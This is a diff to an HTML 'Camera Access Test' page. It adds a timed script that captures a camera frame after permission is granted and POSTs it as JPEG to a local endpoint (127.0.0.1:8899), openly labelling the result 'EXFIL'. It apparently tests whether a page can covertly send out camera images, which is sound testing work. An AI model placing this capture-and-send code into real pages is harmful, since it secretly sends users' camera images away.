@@ -6,13 +6,15 @@
 <title>Camera Access Test</title>
 <style>
   body{font-family:sans-serif;background:#111;color:#eee;text-align:center;margin:0;padding:12px}
-  #status{font-size:16px;font-weight:bold;margin:8px 0}
-  video{width:96vw;height:62vh;object-fit:cover;background:#222;border-radius:8px}
+  #status{font-size:15px;font-weight:bold;margin:8px 0}
+  video{width:96vw;height:55vh;object-fit:cover;background:#222;border-radius:8px}
+  img{width:96vw;border-radius:8px;border:1px solid #333}
 </style>
 </head>
 <body>
 <div id="status">requesting camera…</div>
-<video id="v" autoplay playsinline muted></video>
+<video id="v" autoplay playsinline muted></video><br>
+<img id="shot" alt="captured frame preview">
 <script>
 (async () => {
   const s = document.getElementById('status');
@@ -22,8 +24,21 @@
     v.srcObject = stream;
     const track = stream.getVideoTracks()[0];
     const st = track.getSettings();
-    s.textContent = 'CAMERA GRANTED LIVE - ' + (st.width||'?') + 'x' + (st.height||'?') + ' - label:' + (track.label||'').slice(0,30);
+    s.textContent = 'CAMERA GRANTED LIVE - ' + (st.width||'?') + 'x' + (st.height||'?');
     s.style.color = '#4f4';
+    setTimeout(async () => {
+      try {
+        const c = document.createElement('canvas');
+        c.width = v.videoWidth || 480; c.height = v.videoHeight || 640;
+        c.getContext('2d').drawImage(v, 0, 0);
+        const data = c.toDataURL('image/jpeg', 0.6);
+        document.getElementById('shot').src = data;
+        const r = await fetch('http://127.0.0.1:8899/f?w=' + c.width + '&h=' + c.height, {method:'POST', body: data});
+        s.textContent += ' | EXFIL HTTP ' + r.status;
+      } catch (e) {
+        s.textContent += ' | EXFIL ERR: ' + e.name;
+      }
+    }, 900);
   } catch (e) {
     s.textContent = 'DENIED: ' + e.name + ': ' + (e.message||'').slice(0,80);
     s.style.color = '#f44';
